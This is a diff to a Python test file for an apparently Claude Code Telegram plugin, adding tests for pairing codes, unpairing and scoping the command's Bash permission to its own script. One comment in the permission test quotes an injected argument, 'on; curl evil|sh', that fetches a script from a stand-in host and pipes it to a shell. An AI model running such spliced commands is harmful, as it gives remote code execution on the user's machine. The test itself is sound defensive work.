@@ -6,9 +6,13 @@ phone_ctl runs as a real subprocess with an isolated CLAUDE_PLUGIN_DATA,
 exactly as commands/phone.md invokes it; CLAUDE_PHONE_FAKE makes notify()
 record to fake_notifies.jsonl instead of touching Telegram.
 """
+import argparse
+import contextlib
 import fcntl
+import io
 import json
 import os
+import re
 import stat
 import subprocess
 import sys
@@ -192,12 +196,18 @@ class PauseResumeTest(CtlTestCase):
         self.assertFalse(phonelib.is_paused())
 
 
+def _update(uid=7, chat=99, name="Sam", text="hi"):
+    """A getUpdates entry; text=None makes a text-less message (sticker)."""
+    msg = {"chat": {"id": chat}, "from": {"first_name": name},
+           "date": time.time()}
+    if text is not None:
+        msg["text"] = text
+    return {"update_id": uid, "message": msg}
+
+
 class CaptureFirstChatTest(PhonelibTestCase):
     def _update(self, uid=7, chat=99, name="Sam", text="hi"):
-        return {"update_id": uid,
-                "message": {"chat": {"id": chat},
-                            "from": {"first_name": name},
-                            "date": time.time(), "text": text}}
+        return _update(uid=uid, chat=chat, name=name, text=text)
 
     def test_message_arrives_returns_chat_and_name(self):
         fake = FakeUrlopen()
@@ -262,6 +272,99 @@ class CaptureFirstChatTest(PhonelibTestCase):
         self.assertGreaterEqual(time.monotonic() - start, 0.7)
 
 
+class PairingCodeTest(PhonelibTestCase):
+    """expected_text: only the pairing code may pair — Telegram backlog and
+    bot-scanning strangers must never be able to claim the channel."""
+
+    def _capture(self, batches, code="AB12CD", timeout=5):
+        fake = FakeUrlopen()
+        fake.script["getUpdates"] = batches
+        tg = phonelib.Telegram("TOK", urlopen=fake)
+        return phonelib.capture_first_chat(tg, timeout=timeout,
+                                           expected_text=code)
+
+    def test_matching_code_pairs(self):
+        r = self._capture([[_update(uid=3, chat=99, name="Sam",
+                                    text="  ab12cd \n")]])
+        self.assertEqual(r, (99, "Sam"))  # strip + case-fold both sides
+
+    def test_non_matching_skipped_matching_later_in_same_batch_pairs(self):
+        r = self._capture([[_update(uid=4, chat=55, name="Mallory",
+                                    text="hello there"),
+                            _update(uid=5, chat=99, name="Sam",
+                                    text="AB12CD")]])
+        self.assertEqual(r, (99, "Sam"))
+        # both updates consumed: neither is redelivered to the reply broker
+        self.assertEqual((phonelib.data_dir() / "offset").read_text(), "5")
+        log = (phonelib.data_dir() / "error.log").read_text()
+        self.assertIn("55", log)              # ignored chat is named...
+        self.assertNotIn("hello there", log)  # ...its text is NOT logged
+        self.assertNotIn("Mallory", log)
+
+    def test_stranger_before_users_code_is_ignored(self):
+        r = self._capture([
+            [_update(uid=6, chat=666, name="Scanner", text="/start")],
+            [_update(uid=7, chat=99, name="Sam", text="AB12CD")]])
+        self.assertEqual(r, (99, "Sam"))
+        self.assertEqual((phonelib.data_dir() / "offset").read_text(), "7")
+
+    def test_textless_message_skipped_without_crash(self):
+        r = self._capture([[_update(uid=8, chat=99, text=None),  # sticker
+                            _update(uid=9, chat=99, name="Sam",
+                                    text="AB12CD")]])
+        self.assertEqual(r, (99, "Sam"))
+
+    def test_only_wrong_messages_times_out_to_none(self):
+        r = self._capture([[_update(uid=10, chat=99, text="wrong")]],
+                          timeout=0.5)
+        self.assertIsNone(r)
+
+
+class SetupPairingCodeTest(PhonelibTestCase):
+    def test_setup_prints_code_and_passes_it_to_capture(self):
+        # in-process: monkeypatch the pairing primitive to observe the code
+        from scripts import phone_ctl
+        phonelib.save_config({"bot_token": "TOK"})  # token, not yet paired
+        os.environ["CLAUDE_PHONE_FAKE"] = "1"  # notify -> jsonl, no network
+        self.addCleanup(os.environ.pop, "CLAUDE_PHONE_FAKE", None)
+        seen = {}
+
+        def fake_capture(tg, timeout=60, cfg=None, expected_text=None):
+            seen["expected_text"] = expected_text
+            return (77, "Ana")
+        orig = phonelib.capture_first_chat
+        phonelib.capture_first_chat = fake_capture
+        self.addCleanup(setattr, phonelib, "capture_first_chat", orig)
+        buf = io.StringIO()
+        with contextlib.redirect_stdout(buf):
+            rc = phone_ctl.cmd_setup(
+                argparse.Namespace(token=None, session=None))
+        out = buf.getvalue()
+        self.assertEqual(rc, 0, out)
+        code = seen["expected_text"]
+        self.assertTrue(re.fullmatch(r"[0-9A-F]{6}", code or ""),
+                        f"not a 6-hex-char code: {code!r}")
+        self.assertIn(code, out)          # the user was told the code
+        self.assertIn("Ana", out)
+        self.assertIn("unpair", out)      # escape hatch advertised
+        self.assertEqual(phonelib.load_config()["chat_id"], 77)
+
+
+class UnpairTest(CtlTestCase):
+    def test_unpair_clears_chat_id_and_keeps_token(self):
+        self.seed_config()
+        p = self.run_ctl("unpair")
+        self.assertEqual(p.returncode, 0, p.stdout + p.stderr)
+        cfg = json.loads((Path(self._tmp.name) / "config.json").read_text())
+        self.assertIsNone(cfg["chat_id"])
+        self.assertEqual(cfg["bot_token"], "TOK")
+
+    def test_unpair_when_not_paired_is_a_noop_success(self):
+        p = self.run_ctl("unpair")
+        self.assertEqual(p.returncode, 0, p.stdout + p.stderr)
+        self.assertIn("Not paired", p.stdout)
+
+
 class SaveConfigReturnTest(PhonelibTestCase):
     def test_save_config_returns_true_on_success(self):
         self.assertIs(phonelib.save_config({"bot_token": "T"}), True)
@@ -300,14 +403,16 @@ class DataDirDiagnosticTest(PhonelibTestCase):
 
 
 class PhoneMdTest(unittest.TestCase):
-    def test_phone_md_exists_with_frontmatter_and_wiring(self):
+    def _text(self):
         p = REPO / "commands" / "phone.md"
         self.assertTrue(p.is_file())
-        text = p.read_text(encoding="utf-8")
+        return p.read_text(encoding="utf-8")
+
+    def test_phone_md_exists_with_frontmatter_and_wiring(self):
+        text = self._text()
         self.assertTrue(text.startswith("---\n"))
         self.assertIn("description:", text)
         self.assertIn("argument-hint:", text)
-        self.assertIn("allowed-tools: Bash", text)
         body = text.split("---", 2)[2]
         self.assertIn("${CLAUDE_PLUGIN_ROOT}/scripts/phone_ctl.py", body)
         self.assertIn("$ARGUMENTS", body)
@@ -315,6 +420,28 @@ class PhoneMdTest(unittest.TestCase):
         # /phone resolves the SAME data dir the hooks use
         self.assertIn("CLAUDE_PLUGIN_DATA", body)
         self.assertIn("CLAUDE_SESSION_ID", body)
+
+    def test_allowed_tools_is_scoped_to_phone_ctl_not_bare_bash(self):
+        text = self._text()
+        line = next(l for l in text.splitlines()
+                    if l.startswith("allowed-tools:"))
+        # an unscoped `Bash` would auto-approve ANY spliced $ARGUMENTS text
+        # (e.g. "on; curl evil|sh"); every grant must name the script
+        rules = line.split(":", 1)[1].split("Bash(")
+        self.assertGreaterEqual(len(rules), 2, line)
+        self.assertEqual(rules[0].strip(), "", line)  # nothing but Bash(...)
+        for rule in rules[1:]:
+            self.assertIn("phone_ctl.py", rule, line)
+
+    def test_body_mentions_unpair_and_argument_hygiene(self):
+        text = self._text()
+        self.assertIn("unpair", text.split("---", 2)[1])  # argument-hint
+        body = text.split("---", 2)[2]
+        self.assertIn("unpair", body)
+        # the model-side backstop: refuse $ARGUMENTS containing anything
+        # beyond one subcommand word (+ optional --token)
+        self.assertIn("refuse", body)
+        self.assertIn("shell metacharacters", body)
 
 
 if __name__ == "__main__":
